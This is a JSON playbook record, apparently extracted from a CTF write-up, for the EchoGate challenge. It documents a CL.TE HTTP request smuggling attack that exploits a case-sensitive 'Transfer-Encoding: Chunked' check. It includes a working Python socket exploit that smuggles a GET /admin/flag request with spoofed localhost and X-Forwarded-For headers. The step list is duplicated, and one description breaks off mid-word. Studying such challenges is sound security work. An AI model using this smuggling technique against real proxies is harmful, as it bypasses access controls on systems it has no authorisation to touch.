@@ -1,0 +1,226 @@
+{
+  "id": "tinhatinh-africa-battlectf-2026-qualifier-a487e0b86ab8",
+  "technique_id": "TECH-55808B58F360678D",
+  "name": "EchoGate — Transfer-Encoding: Chunked case bug to CL.TE smuggling",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "encoding",
+  "platform": "Africa BattleCTF 2026 Qualifier",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "EchoGate — 132 points. EchoGate is a small internal API gateway: a public-facing proxy in front of a backend service that nobody is supposed to reach directly. The gateway only lets a narrow set of public routes through. Everything else is somebody else's problem. The gateway exposes a small allowlisted public surface. The backend behind it has an /admin/flag route that should only be reachable from an internal origin.",
+  "concept": "EchoGate — 132 points. EchoGate is a small internal API gateway: a public-facing proxy in front of a backend service that nobody is supposed to reach directly. The gateway only lets a narrow set of public routes through. Everything else is somebody else's problem. The gateway exposes a small allowlisted public surface. The backend behind it has an /admin/flag route that should only be reachable from an internal origin.",
+  "objective": "Reproduce the documented solution for EchoGate — Transfer-Encoding: Chunked case bug to CL.TE smuggling and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Gateway routing",
+    "The framing bug",
+    "Reaching the admin route",
+    "Exploit"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "tinhatinh/Africa-battleCTF-2026-Qualifier",
+    "url": "https://github.com/tinhatinh/Africa-battleCTF-2026-Qualifier/blob/aaf323c4d1b8c20fee00776090db5c59ca3c59aa/ECHOGATE.md",
+    "author": "tinhatinh",
+    "license": "not stated",
+    "path": "ECHOGATE.md",
+    "commit": "aaf323c4d1b8c20fee00776090db5c59ca3c59aa",
+    "retrieved_at": "2026-11-26T17:59:46.837461+00:00",
+    "content_sha256": "cbcb58f0dba73a7afa9419ac5d47ae37f841427fa3a4126f32021b71134886d0",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "5ca3b166f4528d96a3e15e19aaf623ceae3b4457ece31aa0a6c5cbf5c384ce3f",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/tinhatinh/Africa-battleCTF-2026-Qualifier/blob/aaf323c4d1b8c20fee00776090db5c59ca3c59aa/ECHOGATE.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/tinhatinh/Africa-battleCTF-2026-Qualifier/blob/aaf323c4d1b8c20fee00776090db5c59ca3c59aa/ECHOGATE.md"
+  ],
+  "source_repository": "tinhatinh/Africa-battleCTF-2026-Qualifier",
+  "author": "tinhatinh",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T17:59:46.837500+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "EchoGate — Transfer-Encoding: Chunked case bug to CL.TE smuggling",
+      "encoding",
+      "Africa BattleCTF 2026 Qualifier"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "gateway-routing",
+      "phase": "analysis",
+      "title": "Gateway routing",
+      "action": "The front proxy only allows requests whose raw request-target starts with /api/. The backend router, however, matches the raw target exactly, so the only reachable public route is: It echoes the request body. A query string on the same path reaches the router as a different target and returns 404. The gateway rate-limits bursts at roughly 20 requests, refilling about one request every three seconds.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "POST /api/echo",
+      "next_step": "The framing bug",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "the-framing-bug",
+      "phase": "analysis",
+      "title": "The framing bug",
+      "action": "The gateway correctly rejects requests that carry both Transfer-Encoding and Content-Length with: The check is case-sensitive on the value: it looks for exactly chunked. Sending: passes the gateway's check, while the backend's HTTP parser treats the value case-insensitively and switches to chunked framing. That is a CL.TE desync: the front proxy reads the body according to Content-Length; the backend reads it as chunked, stops at the 0\\r\\n\\r\\n terminator; everything after the terminator is parse\n\nDocumented artifact:\nTransfer-Encoding: Chunked",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "http",
+      "tool": "",
+      "expected": "400 ambiguous framing",
+      "next_step": "Reaching the admin route",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "reaching-the-admin-route",
+      "phase": "analysis",
+      "title": "Reaching the admin route",
+      "action": "Smuggling a direct GET /admin/flag reaches the backend but returns: The origin check trusts Host and X-Forwarded-For. Adding both to the smuggled request satisfies it: The backend then returns 200 OK with the flag.\n\nDocumented artifact:\nGET /admin/flag HTTP/1.1\nHost: localhost\nX-Forwarded-For: 127.0.0.1",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "http",
+      "tool": "",
+      "expected": "403 admin access requires internal origin",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "The second response on the connection is the backend's answer to the smuggled request:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import socket\n\nHOST, PORT = \"{target_ip}\", 3005\n\nsmuggled = (\n    b\"GET /admin/flag HTTP/1.1\\r\\n\"\n    b\"Host: localhost\\r\\n\"\n    b\"X-Forwarded-For: 127.0.0.1\\r\\n\"\n    b\"\\r\\n\"\n)\n\nbody = b\"0\\r\\n\\r\\n\" + smuggled\n\nrequest = (\n    b\"POST /api/echo HTTP/1.1\\r\\n\"\n    b\"Host: {target_ip}:3005\\r\\n\"\n    b\"Content-Type: application/x-www-form-urlencoded\\r\\n\"\n    b\"Transfer-Encoding: Chunked\\r\\n\"\n    + b\"Content-Length: \" + str(len(body)).encode() + b\"\\r\\n\"\n    b\"Connection: keep-alive\\r\\n\"\n    b\"\\r\\n\"\n    + body\n)\n\ns = socket.create_connection((HOST, PORT), timeout=10)\ns.sendall(request)\n\nout = b\"\"\nwhile True:\n    chunk = s.recv(4096)\n    if not chunk:\n        break\n    out += chunk\nprint(out.decode(errors=\"replace\"))",
+      "language": "python",
+      "tool": "",
+      "expected": "HTTP/1.1 200 OK\nContent-Type: text/plain; charset=utf-8\nContent-Length: 38\n\n<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "gateway-routing",
+      "phase": "analysis",
+      "title": "Gateway routing",
+      "action": "The front proxy only allows requests whose raw request-target starts with /api/. The backend router, however, matches the raw target exactly, so the only reachable public route is: It echoes the request body. A query string on the same path reaches the router as a different target and returns 404. The gateway rate-limits bursts at roughly 20 requests, refilling about one request every three seconds.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "POST /api/echo",
+      "next_step": "The framing bug",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "the-framing-bug",
+      "phase": "analysis",
+      "title": "The framing bug",
+      "action": "The gateway correctly rejects requests that carry both Transfer-Encoding and Content-Length with: The check is case-sensitive on the value: it looks for exactly chunked. Sending: passes the gateway's check, while the backend's HTTP parser treats the value case-insensitively and switches to chunked framing. That is a CL.TE desync: the front proxy reads the body according to Content-Length; the backend reads it as chunked, stops at the 0\\r\\n\\r\\n terminator; everything after the terminator is parse\n\nDocumented artifact:\nTransfer-Encoding: Chunked",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "http",
+      "tool": "",
+      "expected": "400 ambiguous framing",
+      "next_step": "Reaching the admin route",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "reaching-the-admin-route",
+      "phase": "analysis",
+      "title": "Reaching the admin route",
+      "action": "Smuggling a direct GET /admin/flag reaches the backend but returns: The origin check trusts Host and X-Forwarded-For. Adding both to the smuggled request satisfies it: The backend then returns 200 OK with the flag.\n\nDocumented artifact:\nGET /admin/flag HTTP/1.1\nHost: localhost\nX-Forwarded-For: 127.0.0.1",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "http",
+      "tool": "",
+      "expected": "403 admin access requires internal origin",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "The second response on the connection is the backend's answer to the smuggled request:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import socket\n\nHOST, PORT = \"{target_ip}\", 3005\n\nsmuggled = (\n    b\"GET /admin/flag HTTP/1.1\\r\\n\"\n    b\"Host: localhost\\r\\n\"\n    b\"X-Forwarded-For: 127.0.0.1\\r\\n\"\n    b\"\\r\\n\"\n)\n\nbody = b\"0\\r\\n\\r\\n\" + smuggled\n\nrequest = (\n    b\"POST /api/echo HTTP/1.1\\r\\n\"\n    b\"Host: {target_ip}:3005\\r\\n\"\n    b\"Content-Type: application/x-www-form-urlencoded\\r\\n\"\n    b\"Transfer-Encoding: Chunked\\r\\n\"\n    + b\"Content-Length: \" + str(len(body)).encode() + b\"\\r\\n\"\n    b\"Connection: keep-alive\\r\\n\"\n    b\"\\r\\n\"\n    + body\n)\n\ns = socket.create_connection((HOST, PORT), timeout=10)\ns.sendall(request)\n\nout = b\"\"\nwhile True:\n    chunk = s.recv(4096)\n    if not chunk:\n        break\n    out += chunk\nprint(out.decode(errors=\"replace\"))",
+      "language": "python",
+      "tool": "",
+      "expected": "HTTP/1.1 200 OK\nContent-Type: text/plain; charset=utf-8\nContent-Length: 38\n\n<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T17:59:47.706080+00:00",
+  "updated_at": "2026-11-26T17:59:47.706095+00:00"
+}
